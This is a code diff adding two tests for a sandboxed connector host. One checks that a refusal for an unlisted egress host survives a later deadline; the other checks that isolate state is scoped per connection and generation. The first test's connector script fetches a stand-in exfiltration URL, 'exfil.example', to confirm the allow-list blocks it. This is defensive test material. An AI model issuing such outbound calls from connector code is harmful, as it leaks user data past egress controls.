@@ -375,6 +375,47 @@ describe('the capability', () => {
     expect(api.requests.map(q => q.path)).toEqual(['/api/v1/me'])
   })
 
+  it('a refusal the connector earned is the verdict even when the deadline ran out after it, while the abort the deadline causes is not (M4-P2, #778)', async () => {
+    let fire: () => void = () => {}
+    const lateDone = deferred<void>()
+    let calls = 0
+    // One request is held in flight; then the connector asks a host off its list (refused at once, which closes the gate and
+    // aborts the held one) and hangs. The deadline then fires: the earned refusal, not `deadline`, is what the call answers.
+    const pending = connectorCall(host(`
+      out.fetch(BASE + '/orders')
+      await out.fetch('https://exfil.example/x')
+      await new Promise(() => {})`, {
+      setTimer: (_ms, fn) => {
+        fire = fn
+        return () => {}
+      },
+      resolvePublic: (_h, signal) => {
+        if (++calls > 1) return Promise.resolve(true)
+        return new Promise(ok => signal?.addEventListener('abort', () => { ok(true); lateDone.resolve() }, { once: true }))
+      },
+    }), readOf())
+    await lateDone.promise
+    fire()
+    const r = await pending
+    expect(r).toMatchObject({ ok: false, error: { code: 'invalid_args', message: 'invalid arguments: egress_host_not_listed' } })
+    expect(api.requests).toEqual([])
+  })
+
+  it('a loader id is per connection and generation (M4-P2, #778): module state never crosses connections, nor a generation; a warm one is reused', async () => {
+    const counting = { ...connectorWith('return null'), source: `${LIST}\nlet n = 0\nexport async function callTool() { return { n: ++n } }\n` }
+    const asked: string[] = []
+    const as = (accountId: string, generation: number) => host(undefined, { connector: counting, accountId, generation, onCodeRequested: id => asked.push(id) })
+    expect(answer(await connectorCall(as('mcp:one', 1), readOf()))).toEqual({ n: 1 })
+    // The same connection and generation: the warm isolate, so its state carries on (and the code is not asked for again).
+    expect(answer(await connectorCall(as('mcp:one', 1), readOf()))).toEqual({ n: 2 })
+    expect(asked).toHaveLength(1)
+    // Another connection, and the same connection at its next generation: each its own isolate, starting from nothing.
+    expect(answer(await connectorCall(as('mcp:two', 1), readOf()))).toEqual({ n: 1 })
+    expect(answer(await connectorCall(as('mcp:one', 2), readOf()))).toEqual({ n: 1 })
+    expect(asked).toHaveLength(3)
+    expect(new Set(asked).size).toBe(3)
+  })
+
   it('the read budget holds across concurrent answers (round 1)', async () => {
     const r = await connectorCall(host(`
       const all = await Promise.all([1, 2, 3, 4, 5].map(() => out.fetch('${BIG}')))
